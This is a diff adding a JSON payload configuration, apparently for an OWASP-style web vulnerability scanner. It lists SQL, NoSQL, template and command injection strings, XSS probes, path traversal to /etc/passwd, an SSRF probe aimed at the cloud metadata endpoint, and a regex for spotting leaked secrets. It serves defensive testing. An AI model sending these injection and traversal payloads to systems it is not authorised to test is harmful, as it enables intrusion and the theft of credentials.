@@ -1,0 +1,108 @@
+{
+  "name": "owasp-default",
+  "schemaVersion": 1,
+  "payloadSets": {
+    "sqli": [
+      "' OR '1'='1",
+      "'--",
+      "1;WAITFOR DELAY '0:0:5'--",
+      "' UNION SELECT NULL--",
+      "CW-SQLI-' OR 1=1--",
+      "1' AND SLEEP(5)--",
+      "1' WAITFOR DELAY '0:0:5'--",
+      "1' AND pg_sleep(5)--",
+      "' OR ''='",
+      "1) OR 1=1--",
+      "' AND 1=CAST('x' AS INT)--",
+      "1' AND EXTRACTVALUE(1,CONCAT(0x7e,'CW'))--"
+    ],
+    "xss": [
+      "<script>1</script>",
+      "\"><img src=x onerror=1>",
+      "javascript:1",
+      "\"><svg onload=alert(1)>",
+      "CW-<img src=x onerror=alert(1)>",
+      "';alert(1);//"
+    ],
+    "command": [
+      "; id",
+      "| id",
+      "`id`",
+      "$(id)",
+      "CW-$(id)",
+      "CW-;cat /etc/passwd",
+      "CW-& whoami",
+      "CW-%0a id"
+    ],
+    "path": [
+      "../../../../etc/passwd",
+      "..\\..\\..\\windows\\win.ini",
+      "CW-../../../../etc/passwd",
+      "CW-..%2f..%2f..%2fetc%2fpasswd",
+      "CW-C:\\Windows\\win.ini",
+      "CW-....//....//etc/passwd"
+    ],
+    "oversized": [
+      "CW-OVERSIZED-65536"
+    ],
+    "typeConfusion": [
+      "true",
+      "null",
+      "[]",
+      "{}",
+      "-1"
+    ],
+    "nosql": [
+      "{\"$gt\":\"\"}",
+      "{\"$ne\":null}",
+      "{\"$where\":\"sleep(5000)\"}",
+      "' || '1'=='1",
+      "'; return true; //"
+    ],
+    "template": [
+      "{{7*7}}",
+      "${7*7}",
+      "<%= 7*7 %>",
+      "#{7*7}",
+      "CW-{{7*7}}"
+    ],
+    "unicode": [
+      "CW-\u202e",
+      "CW-\u0000",
+      "CW-\n",
+      "CW-\uff1cscript\uff1e",
+      "CW-\ud83d\udd25"
+    ],
+    "oast": [
+      "${OAST}",
+      "${OAST}/ssrf?url=http://169.254.169.254/latest/meta-data/"
+    ]
+  },
+  "checks": [
+    {
+      "id": "cleartext-transport",
+      "kind": "transport",
+      "params": {
+        "requireTls": "true"
+      }
+    },
+    {
+      "id": "sensitive-value-in-frame",
+      "kind": "regexFrame",
+      "params": {
+        "pattern": "(?i)[\"']?(?:password|secret|api[_-]?key|token)[\"']?\\s*[:=]\\s*[\"']?(?!null\\b|true\\b|false\\b)[A-Za-z0-9._~+/=-]{6,}"
+      }
+    }
+  ],
+  "oracle": {
+    "errorStrings": [
+      "SQLException",
+      "SQLSTATE",
+      "ORA-",
+      "syntax error",
+      "stack trace",
+      "Exception in"
+    ],
+    "timingThresholdMs": 1000
+  }
+}
